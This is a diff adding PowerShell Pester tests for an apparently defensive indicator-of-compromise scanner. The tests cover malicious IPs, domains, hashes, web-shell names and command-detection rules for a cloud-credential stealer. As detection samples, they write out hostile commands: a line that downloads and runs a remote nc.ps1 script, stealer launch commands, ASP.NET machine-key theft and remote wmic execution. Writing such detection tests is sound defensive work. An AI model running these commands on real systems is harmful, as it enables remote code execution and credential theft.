@@ -1937,3 +1937,161 @@ Describe '2.2.2 quick fixes' {
         }
     }
 }
+
+Describe '2.3.0 vendor batch: Elastic, Lupovis, Acronis TRU, Cynet, Kaseya' {
+    Context '#5 first-hand network indicators and hashes' {
+        It 'lists the new IPs' {
+            foreach ($ip in '186.240.199.73', '69.48.229.90', '149.104.111.81', '179.43.140.215', '172.245.80.44', '141.95.72.59', '15.235.234.199', '38.76.210.37') {
+                $IocIPs | Should -Contain $ip
+            }
+        }
+        It 'lists the new hosts by exact name' {
+            foreach ($d in 'openclowrestui.com', 'localaiphotoshop.com', 'near-copper-alligator.myfilebase.com', 'docushare.b-cdn.net', 'greedycat.oss-cn-hongkong.aliyuncs.com', 'downlsrv.com') {
+                $IocDomains | Should -Contain $d
+            }
+        }
+        It 'lists the new SHA-256 hashes' {
+            foreach ($h in '42f6ad2519861fa5a4b95ec8bebc6f37c600c6f68acccb1410e0becf990603c7', '874821f875cd379afcc8a041aeae03233b1ca38e70ce813f1695253ba9ba3235',
+                'd5046cdc58e9defb778d7c2eda85fcabf03d50dfd8f9cefb3b1f5b03fe1718ec', 'd68da6f6700869d5bae41a9df9eb88ae2c6d58fa3ca57f527e7d3ee9e8f83bc8',
+                '2f87b0754e7e7dae88e753e29a890d65f0c3edcb6fe688fc97fd8237afb71495', '69c51deecd92d7b1be6436d8fd81c49a6e6a6e4298210cf1dd13331647eb63b1',
+                '359da271d6edf327c626a7048780f8eaa30f4df0564da5d905686b8b4afe4d64', '9f43186ff13c5ff299c1b52b7ba1bfb82f7a48c7cd9620c9d66a58b99a565363',
+                '10c58333f032cb49dc5762472184b66505cc975b1897056dd27f07eb2d294b2c', 'f93c03e96ae19053fd74d169acc4785889d361942afb0dea11de94ae26872476',
+                '87c3415fb09ef45b154ec20a18abdb8a7ee1918ae83f0c9670f5040355bc6429', '2ce7cee27db44244b8c782f6873eecf1027600c5862946ef93a8243f15abd527',
+                '257d7f44fca6e5b99af399ad4640d3f6eabcbcd3313cafde6ea5bc5d4daf2d90', '78fad8d511290c6a6dfdb94d15e3d7e558b4eeaaf3ad373c4df2d9cb8ae3f9a5',
+                'c1a5c7c09fd05faa94973c9015c195a629c05c9525621826978274c9c210ad0c', 'd9fff802b2390e45d803a770a2264a0544945ada52fd0203ef5d55c4ef39a0bc',
+                '54d64779b155cfc8a972ce4ffa35174e48790ada4f862a39aaef402e3b917009', 'f7ad94dd80c54168eb486024dd143143543c0e930e4d6789d37b49c3d4088579',
+                '70845295fef0c8939d1e3ee5700558f5a941b4fb680a1b899063cb0a26904f64', 'f83560719a0054cb9911811372d0fcb2d8b3704d30c5503cd0aeeccda3dc6b4b',
+                'd2fcf28897ddc2137141d838b734664ff7592e03fcd467a433a51cb4976b4fb1', '27b17a1ebe7ce651ece0cb3a4992c8e696e0d83703613adb97f9b1446bd65768') {
+                $IocHashes.ContainsKey($h) | Should -BeTrue
+            }
+        }
+        It 'leaves out public tools, a possibly legitimate driver, a public pool and a likely compromised site' {
+            foreach ($h in 'b42cb4f7c7f085403e2e4fa58df1f5e781807bc13021ea982ba0ecea3e97352f', '0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036',
+                '94795fd89366e01bd6ce6471ff27c3782e2e16377a848426cf0b2e6baee9449b', '5ab36c116767eaae53a466fbc2dae7cfd608ed77721f65e83312037fbd57c946') {
+                $IocHashes.ContainsKey($h) | Should -BeFalse
+            }
+            $IocDomains | Should -Not -Contain 'xmr-eu1.nanopool.org'
+            $IocDomains | Should -Not -Contain 'foxxdentalpbx.mtechli.com'
+        }
+    }
+
+    Context '#6 nms / nc.ps1 cloud-credential stealer (Sophos, Acronis TRU, Kaseya)' {
+        It 'rates the relay hosts High by exact name' {
+            foreach ($u in 'iex((iwr -usebasicparsing https://relay.coral-86.eu.org/nc.ps1).content)', 'https://nemesis-relay.coral-86-2.workers.dev/nc.ps1', 'https://nemesis-relay.infraestrutura-dab.workers.dev/nc.ps1') {
+                $u | Should -Match $DomainRegex
+                (Get-NetIocRating $u).Severity | Should -Be 'High'
+            }
+        }
+        It 'never lists a shared parent domain' {
+            foreach ($d in 'workers.dev', 'eu.org', 'myfilebase.com', 'b-cdn.net', 'aliyuncs.com') { $IocDomains | Should -Not -Contain $d }
+            'https://some-app.workers.dev/index.js' | Should -Not -Match $DomainRegex
+        }
+        It 'finds the stealer in <Text>' -ForEach @(
+            @{ Text = 'powershell -ep bypass -File C:\Windows\Temp\nemesis_collect.ps1' }
+            @{ Text = 'type %TEMP%\nemesis_part_03.txt' }
+            @{ Text = '$env:NEM_C2 = "https://x"' }
+            @{ Text = 'echo nms-6f2a91c4' }
+            @{ Text = 'rundll32 C:\Windows\Temp\ps_7194d050.dat,PsRun' }
+        ) {
+            Test-CmdIoc $Text | Should -BeTrue
+        }
+        It 'knows the stealer files in Temp: <Name>' -ForEach @(
+            @{ Name = 'nemesis_part_03.txt' }; @{ Name = 'nemesis_collect.ps1' }; @{ Name = 'ps_7194d050.dat' }
+        ) {
+            $Name | Should -Match $TempNameRegex
+        }
+    }
+
+    Context '#7 names, paths and markers' {
+        It 'rates scheduled task <Name> as <Sev>' -ForEach @(
+            @{ Name = 'WinHostUpdate'; Sev = 'High' }; @{ Name = 'WinHostBoot'; Sev = 'High' }
+            @{ Name = 'ZV7HqjIjz5'; Sev = 'High' };    @{ Name = 'ZV7HqjIjz5Svc'; Sev = 'High' }
+            @{ Name = 'npp_1773'; Sev = 'High' };      @{ Name = 'npp_1773m'; Sev = 'High' }
+            @{ Name = 'WinComponent'; Sev = 'High' };  @{ Name = 'WinWatchdog'; Sev = 'High' }
+            @{ Name = 'MicrosoftEdgeUpdateTask1a2b'; Sev = 'High' }
+            @{ Name = 'WindowsTask'; Sev = 'Medium' }
+        ) {
+            Get-IocTaskSeverity $Name | Should -Be $Sev
+        }
+        It 'ignores ordinary task <Name>' -ForEach @(
+            @{ Name = 'MicrosoftEdgeUpdateTaskMachineCore' }; @{ Name = 'npp_' }; @{ Name = 'npp_updater' }; @{ Name = 'WinHost' }; @{ Name = 'Notepad++ update' }
+        ) {
+            Get-IocTaskSeverity $Name | Should -BeNullOrEmpty
+        }
+        It 'knows the Run values WinHost (Elastic) and suFvKXWtWck (Acronis TRU)' {
+            $RunKeyIocNames | Should -Contain 'WinHost'
+            $RunKeyIocNames | Should -Contain 'suFvKXWtWck'
+        }
+        It 'flags web shell name <Name>' -ForEach @(
+            @{ Name = 'settings_prod_7f3a.aspx' }; @{ Name = 'nxw3b.aspx' }; @{ Name = 'inject_memshell.aspx' }; @{ Name = 'win_upd.aspx' }
+            @{ Name = 'w1a2b3c4d.aspx' }; @{ Name = '_vti_a1b2c3.aspx' }; @{ Name = 'svc_a1B2c3.aspx' }
+        ) {
+            $Name | Should -Match $WebShellNameRx
+        }
+        It 'leaves ordinary page <Name> alone' -ForEach @(
+            @{ Name = 'settings.aspx' }; @{ Name = 'settings_prod.aspx' }; @{ Name = 'win_update.aspx' }; @{ Name = 'default.aspx' }; @{ Name = 'xnxw3b.aspx' }
+        ) {
+            $Name | Should -Not -Match $WebShellNameRx
+        }
+        It 'finds a request to the same web shell names in the IIS log' {
+            '2026-12-11 10:00:00 10.0.0.5 GET /nxw3b.aspx - 443 - 1.2.3.4 - 200' | Should -Match $LogPatterns['Web shell request'].Rx
+            '2026-12-11 10:00:00 10.0.0.5 POST /aspnet_client/settings_prod_a1.aspx - 443 - 1.2.3.4 - 200' | Should -Match $LogPatterns['Web shell request'].Rx
+            '2026-12-11 10:00:00 10.0.0.5 GET /xnxw3b.aspx - 443 - 1.2.3.4 - 200' | Should -Not -Match $LogPatterns['Web shell request'].Rx
+        }
+        It 'treats ARTEX-FLEET status lines as ARTEX markers (Cynet): <Cmd>' -ForEach @(
+            @{ Cmd = 'cmd /c echo ARTEX-FLEET-DL|ok' }; @{ Cmd = 'echo ARTEX-FLEET-PROC|NOT_FOUND' }
+        ) {
+            (Get-CommandRuleMatch $Cmd $true).RuleId | Should -Be 'NEM-ARTEX-001'
+        }
+        It 'does not treat the words "ARTEX fleet" as a marker' {
+            Get-CommandRuleMatch 'notepad "ARTEX fleet notes.txt"' $true | Should -BeNullOrEmpty
+        }
+        It 'finds marker <Text>' -ForEach @(
+            @{ Text = 'cmd /c echo NMSXMARK' }
+            @{ Text = 'cmd /c "set __NEM_1=1"' }
+            @{ Text = 'echo __NO_WEBCONFIG__' }
+            @{ Text = 'powershell -c "[System.Web.Configuration.WebConfigurationManager]::GetSection(\"system.web/machineKey\")"' }
+        ) {
+            Test-CmdIoc $Text | Should -BeTrue
+        }
+        It 'counts GetSection("system.web/machineKey") as machine-key theft' {
+            'WebConfigurationManager.GetSection("system.web/machineKey")' | Should -Match $Harvest['ASP.NET machine keys']
+        }
+        It 'matches the iis-scan/1.0 User-Agent (Lupovis) as a scanner tool' {
+            'iis-scan/1.0' | Should -Match $ScannerUaRx
+            'Mozilla/5.0 (Windows NT 10.0)' | Should -Not -Match $ScannerUaRx
+        }
+        It 'rates the set /a math check High only from the web server' {
+            'cmd /c set /a 1234+5678' | Should -Match $Harvest['Execution check (set /a)']
+            'cmd /c set /a counter+1' | Should -Not -Match $Harvest['Execution check (set /a)']
+            Get-HarvestSeverity 'Execution check (set /a)' $true  | Should -Be 'High'
+            Get-HarvestSeverity 'Execution check (set /a)' $false | Should -Be 'Info'
+        }
+    }
+
+    Context '#16 activity started outside w3wp.exe (Lupovis, Elastic)' {
+        It 'finds <Text>' -ForEach @(
+            @{ Text = 'wmic process call create "C:\ProgramData\x.exe"' }
+            @{ Text = 'wmic /node:10.0.0.5 process call create "cmd /c whoami"' }
+            @{ Text = 'powershell -nop -ep bypass -c "([wmiclass]''Win32_Process'').Create(''C:\x.exe'')"' }
+            @{ Text = 'cmd /c netsh winhttp show proxy' }
+            @{ Text = 'robocopy "\\fs01\Company" NULL /L /S /NJH /NDL /NFL /NC /BYTES /R:0 /W:0' }
+            @{ Text = 'fsutil file createnew C:\Windows\Temp\t40.bin 41943040' }
+        ) {
+            $Text | Should -Match $Harvest['Remote execution and egress checks']
+        }
+        It 'leaves everyday commands alone: <Text>' -ForEach @(
+            @{ Text = 'wmic process list brief' }; @{ Text = 'netsh winhttp set proxy proxy01:8080' }
+            @{ Text = 'robocopy C:\data D:\backup /MIR' }; @{ Text = 'fsutil fsinfo drives' }
+        ) {
+            $Text | Should -Not -Match $Harvest['Remote execution and egress checks']
+        }
+        It 'rates them Medium, or High when the web server started them' {
+            Get-HarvestSeverity 'Remote execution and egress checks' $false | Should -Be 'Medium'
+            Get-HarvestSeverity 'Remote execution and egress checks' $true  | Should -Be 'High'
+        }
+        It 'rates an indicator command High whatever started it' {
+            Get-WebChildSeverity 'C:\ProgramData\MSAgent\pl\npp_ab12c\notepad++.exe' 'notepad++.exe C:\Windows\Temp\nemesis_collect.ps1' | Should -Be 'High'
+        }
+    }
+}
